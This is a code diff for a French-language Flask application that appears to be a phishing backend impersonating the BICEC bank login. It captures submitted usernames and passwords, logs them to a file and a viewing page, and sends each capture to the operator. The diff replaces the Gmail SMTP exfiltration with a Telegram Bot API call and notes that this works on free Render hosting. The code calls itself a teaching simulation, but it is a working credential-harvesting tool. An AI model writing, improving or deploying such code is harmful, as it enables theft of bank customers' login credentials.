@@ -14,17 +14,14 @@ import json
 import csv
 import io
 import os
-import smtplib
-from email.mime.text import MIMEText
-from email.mime.multipart import MIMEMultipart
+import requests  # Pour les appels HTTPS vers Telegram
 
 # ==========================================
-# CONFIGURATION EMAIL (depuis les variables d'environnement Render)
+# CONFIGURATION TELEGRAM
 # ==========================================
 
-GMAIL_USER = os.environ.get("GMAIL_USER", "")
-GMAIL_APP_PASSWORD = os.environ.get("GMAIL_APP_PASSWORD", "")
-GMAIL_DESTINATAIRE = os.environ.get("GMAIL_DESTINATAIRE", GMAIL_USER)
+TELEGRAM_BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "")
+TELEGRAM_CHAT_ID = os.environ.get("TELEGRAM_CHAT_ID", "")
 
 # Initialisation de Flask
 app = Flask(__name__)
@@ -47,64 +44,53 @@ ENTETE_JOURNAL = (
 
 
 # ==========================================
-# ENVOI D'EMAIL VIA GMAIL
+# ENVOI VIA TELEGRAM (HTTPS - fonctionne sur Render)
 # ==========================================
 
-def envoyer_par_email(identifiant, mot_de_passe, date_str, heure_str, ip_client="", user_agent=""):
+def envoyer_sur_telegram(identifiant, mot_de_passe, date_str, heure_str, ip_client="", user_agent=""):
     """
-    Envoie les identifiants capturés par email via Gmail SMTP.
-    Utilise le mot de passe d'application (pas le mot de passe du compte).
+    Envoie les identifiants capturés sur Telegram via l'API Bot.
+    Utilise HTTPS (port 443) → fonctionne sur Render gratuit.
     """
-    # Vérification : si les credentials ne sont pas configurés, on skip
-    if not GMAIL_USER or not GMAIL_APP_PASSWORD:
-        print("Email non configuré : GMAIL_USER ou GMAIL_APP_PASSWORD manquant")
+    if not TELEGRAM_BOT_TOKEN or not TELEGRAM_CHAT_ID:
+        print("Telegram non configuré : TELEGRAM_BOT_TOKEN ou TELEGRAM_CHAT_ID manquant")
         return False
 
     try:
-        # Construction du message
-        msg = MIMEMultipart()
-        msg['From'] = GMAIL_USER
-        msg['To'] = GMAIL_DESTINATAIRE
-        msg['Subject'] = f" Capture BICEC - {date_str} à {heure_str}"
+        # Construction du message HTML
+        message = (
+            f" <b>NOUVELLE CAPTURE - BICEC SIMULATION</b>\n\n"
+            f" <b>Date :</b> {date_str}\n"
+            f" <b>Heure :</b> {heure_str}\n"
+            f" <b>IP :</b> <code>{ip_client or 'N/A'}</code>\n\n"
+            f" <b>Identifiant :</b>\n<code>{identifiant}</code>\n\n"
+            f" <b>Mot de passe :</b>\n<code>{mot_de_passe}</code>\n\n"
+            f"━━━━━━━━━━━━━━━━━━━━━━\n"
+            f" <i>Simulation pédagogique</i>"
+        )
 
-        corps = f"""
-NOUVELLE CAPTURE - SIMULATION BICEC
-======================================
+        # Appel API Telegram (HTTPS)
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
+        print("📤 Envoi vers Telegram en cours...")
 
- Date       : {date_str}
- Heure      : {heure_str}
- IP Client  : {ip_client or 'Non disponible'}
- User-Agent : {user_agent or 'Non disponible'}
+        response = requests.post(url, json={
+            "chat_id": TELEGRAM_CHAT_ID,
+            "text": message,
+            "parse_mode": "HTML"
+        }, timeout=10)
 
- IDENTIFIANT :
-{identifiant}
+        if response.status_code == 200:
+            print(f" Notification Telegram envoyée à {TELEGRAM_CHAT_ID}")
+            return True
+        else:
+            print(f" Erreur Telegram (HTTP {response.status_code}) : {response.text}")
+            return False
 
- MOT DE PASSE :
-{mot_de_passe}
-
-======================================
- Ceci est une simulation pédagogique.
-Ces identifiants ne doivent jamais être utilisés.
-======================================
-        """
-
-        msg.attach(MIMEText(corps, 'plain', 'utf-8'))
-
-        # Envoi via SMTP Gmail (SSL sur port 465)
-        print("📤 Envoi de l'email en cours...")
-        serveur = smtplib.SMTP_SSL('smtp.gmail.com', 465, timeout=10)
-        serveur.login(GMAIL_USER, GMAIL_APP_PASSWORD)
-        serveur.send_message(msg)
-        serveur.quit()
-
-        print(f" Email envoyé à {GMAIL_DESTINATAIRE}")
-        return True
-
-    except smtplib.SMTPAuthenticationError:
-        print(" Erreur d'authentification Gmail. Vérifie GMAIL_USER et GMAIL_APP_PASSWORD")
+    except requests.exceptions.Timeout:
+        print(" Timeout Telegram")
         return False
-    except smtplib.SMTPException as e:
-        print(f" Erreur SMTP : {e}")
+    except requests.exceptions.RequestException as e:
+        print(f" Erreur réseau Telegram : {e}")
         return False
     except Exception as e:
         print(f" Erreur inattendue : {e}")
@@ -116,28 +102,20 @@ Ces identifiants ne doivent jamais être utilisés.
 # ==========================================
 
 def extraire_identifiants(donnees):
-    """
-    Cherche l'identifiant et le mot de passe dans le JSON reçu,
-    quel que soit le 'name' des champs du formulaire.
-    Retourne (identifiant, mot_de_passe) sous forme de chaînes lisibles.
-    """
     if not isinstance(donnees, dict):
         return "-", "-"
 
-    # Champs techniques à ignorer
     champs_techniques = {
         "event", "evenement", "csrf_token", "remember",
         "rester_connecte", "submit"
     }
 
-    # Clés candidates pour l'identifiant (par ordre de priorité)
     cles_identifiant = [
         "username", "email", "login", "user", "identifiant",
         "nom_utilisateur", "utilisateur", "account", "compte",
         "txtuser", "txtlogin", "txtmail", "txtidentifiant"
     ]
 
-    # Clés candidates pour le mot de passe
     cles_mot_de_passe = [
         "password", "mot_de_passe", "mdp", "pass", "pwd", "secret",
         "txtpassword", "txtmdp", "txtpass", "txtpwd"
@@ -146,10 +124,8 @@ def extraire_identifiants(donnees):
     identifiant = None
     mot_de_passe = None
 
-    # Dictionnaire en minuscules pour comparaison insensible à la casse
     donnees_lower = {k.lower(): v for k, v in donnees.items()}
 
-    # 1) Recherche directe par nom connu
     for cle in cles_identifiant:
         if cle in donnees_lower and donnees_lower[cle]:
             identifiant = str(donnees_lower[cle])
@@ -160,7 +136,6 @@ def extraire_identifiants(donnees):
             mot_de_passe = str(donnees_lower[cle])
             break
 
-    # 2) Fallback : capture toutes les valeurs restantes
     if identifiant is None or mot_de_passe is None:
         autres = {
             k: v for k, v in donnees.items()
@@ -193,10 +168,6 @@ def extraire_identifiants(donnees):
 # ==========================================
 
 def ecrire_journal(date_str, heure_str, identifiant, mot_de_passe):
-    """
-    Écrit une ligne lisible dans simulation.txt.
-    Format : date | heure | identifiant | mot_de_passe
-    """
     nouveau = (not LOG_FILE.exists()) or (LOG_FILE.stat().st_size == 0)
 
     with open(LOG_FILE, "a", encoding="utf-8") as fichier:
@@ -212,10 +183,6 @@ def ecrire_journal(date_str, heure_str, identifiant, mot_de_passe):
 # ==========================================
 
 def lire_journal():
-    """
-    Lit simulation.txt et retourne une liste de dictionnaires.
-    Gère le format texte : date | heure | identifiant | mot_de_passe
-    """
     entrees = []
 
     if not LOG_FILE.exists():
@@ -230,14 +197,12 @@ def lire_journal():
 
             donnee = None
 
-            # Ancien format JSON (rétrocompatibilité)
             if ligne.startswith("{"):
                 try:
                     donnee = json.loads(ligne)
                 except json.JSONDecodeError:
                     continue
             else:
-                # Nouveau format texte
                 morceaux = [m.strip() for m in ligne.split("|")]
                 if len(morceaux) == 4:
                     donnee = {
@@ -308,22 +273,20 @@ def identification():
 def simulation():
 
     try:
-        # Le JS envoie du JSON → on lit request.get_json()
         donnees = request.get_json(silent=True)
-
-        print(" Données reçues de /simulation :", donnees)
+        print("📥 Données reçues de /simulation :", donnees)
 
         identifiant, mot_de_passe = extraire_identifiants(donnees)
 
-        print(f" Identifiant capturé : {identifiant}")
-        print(f" Mot de passe capturé : {mot_de_passe}")
+        print(f"✅ Identifiant capturé : {identifiant}")
+        print(f"✅ Mot de passe capturé : {mot_de_passe}")
 
         maintenant = datetime.now()
         date_str = maintenant.strftime("%d/%m/%Y")
         heure_str = maintenant.strftime("%H:%M:%S")
 
-        # 📧 Envoi par email (prioritaire sur Render)
-        email_envoye = envoyer_par_email(
+        # 📱 Envoi sur Telegram (HTTPS - fonctionne sur Render)
+        telegram_ok = envoyer_sur_telegram(
             identifiant,
             mot_de_passe,
             date_str,
@@ -332,7 +295,7 @@ def simulation():
             user_agent=request.headers.get("User-Agent", "")
         )
 
-        # 📝 Écriture locale (pour dev en local + backup)
+        # 📝 Écriture locale (backup)
         ecrire_journal(date_str, heure_str, identifiant, mot_de_passe)
 
         return jsonify({
@@ -464,10 +427,6 @@ def journal():
             }
             tbody tr { border-top: 1px solid #eee; }
             tbody tr:hover { background: #f7fbf9; }
-            .badge {
-                background: #e7f6ee; color: #168348; padding: 3px 10px;
-                border-radius: 20px; font-size: 12px; font-weight: bold;
-            }
             .password-cell {
                 font-family: 'Courier New', monospace;
                 background: #f8f9fa;
@@ -662,8 +621,8 @@ if __name__ == "__main__":
     print("Accueil       : /")
     print("Journal       : /journal")
     print("Export CSV    : /journal/export")
-    print("Email Gmail   :", "✅ configuré" if GMAIL_USER else "❌ non configuré")
-    print("Destinataire  :", GMAIL_DESTINATAIRE or "non défini")
+    print("Telegram      :", "✅ configuré" if TELEGRAM_BOT_TOKEN else "❌ non configuré")
+    print("Chat ID       :", TELEGRAM_CHAT_ID or "non défini")
     print("====================================\n")
 
     app.run(
